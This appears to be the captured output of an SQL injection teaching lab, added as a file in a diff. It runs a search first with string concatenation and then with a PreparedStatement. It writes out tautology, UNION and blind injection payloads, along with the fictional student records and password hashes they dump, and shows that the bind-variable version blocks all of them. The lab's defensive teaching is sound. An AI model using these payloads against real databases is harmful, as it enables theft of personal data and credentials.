@@ -1,0 +1,54 @@
+=== PART 1: VULNERABLE search (string concatenation) ===
+
+[normal search]
+  payload  : Omar
+  SQL sent : SELECT id, full_name, national_id FROM lab_students WHERE full_name LIKE '%Omar%'
+  result   : 1 row(s)
+             1 | Omar Haddad | 9800000001
+
+[in-band: tautology (always true)]
+  payload  : zzz' OR 1=1 --
+  SQL sent : SELECT id, full_name, national_id FROM lab_students WHERE full_name LIKE '%zzz' OR 1=1 --%'
+  result   : 8 row(s)
+             1 | Omar Haddad | 9800000001
+             2 | Layla Nasser | 9800000002
+             3 | Yazan Khoury | 9800000003
+             4 | Lina Saleh | 9800000004
+             5 | Khaled Mansour | 9800000005
+             6 | Dana Qasem | 9800000006
+             7 | Hamza Barakat | 9800000007
+             8 | Rana Daoud | 9800000008
+
+[in-band: UNION (steals the other table)]
+  payload  : zzz' UNION SELECT 0, username, password_hash FROM lab_users --
+  SQL sent : SELECT id, full_name, national_id FROM lab_students WHERE full_name LIKE '%zzz' UNION SELECT 0, username, password_hash FROM lab_users --%'
+  result   : 2 row(s)
+             0 | admin | 9f2c7e41d0aa5b3c8e17f6049a2b1d55
+             0 | registrar | 3b1a6c9d7e2f40581a9c3d6e7f0b2a14
+
+[blind: guess the first 3 characters of the admin hash, one character at a time]
+  recovered prefix: 9f2   <-- leaked without ever seeing the data
+
+=== PART 2: FIXED search (PreparedStatement with a bind variable) ===
+
+[normal search]
+  payload  : Omar
+  SQL sent : SELECT id, full_name, national_id FROM lab_students WHERE full_name LIKE ?   (bind value is the payload as plain text)
+  result   : 1 row(s)
+             1 | Omar Haddad | 9800000001
+
+[in-band: tautology (always true)]
+  payload  : zzz' OR 1=1 --
+  SQL sent : SELECT id, full_name, national_id FROM lab_students WHERE full_name LIKE ?   (bind value is the payload as plain text)
+  result   : 0 row(s)
+
+[in-band: UNION (steals the other table)]
+  payload  : zzz' UNION SELECT 0, username, password_hash FROM lab_users --
+  SQL sent : SELECT id, full_name, national_id FROM lab_students WHERE full_name LIKE ?   (bind value is the payload as plain text)
+  result   : 0 row(s)
+
+[blind: guess the first 3 characters of the admin hash, one character at a time]
+  recovered prefix: ???   (nothing leaked)
+
+Conclusion: with concatenation the payloads read data they should never reach; with a bind variable
+the same payloads are plain text and match nothing.
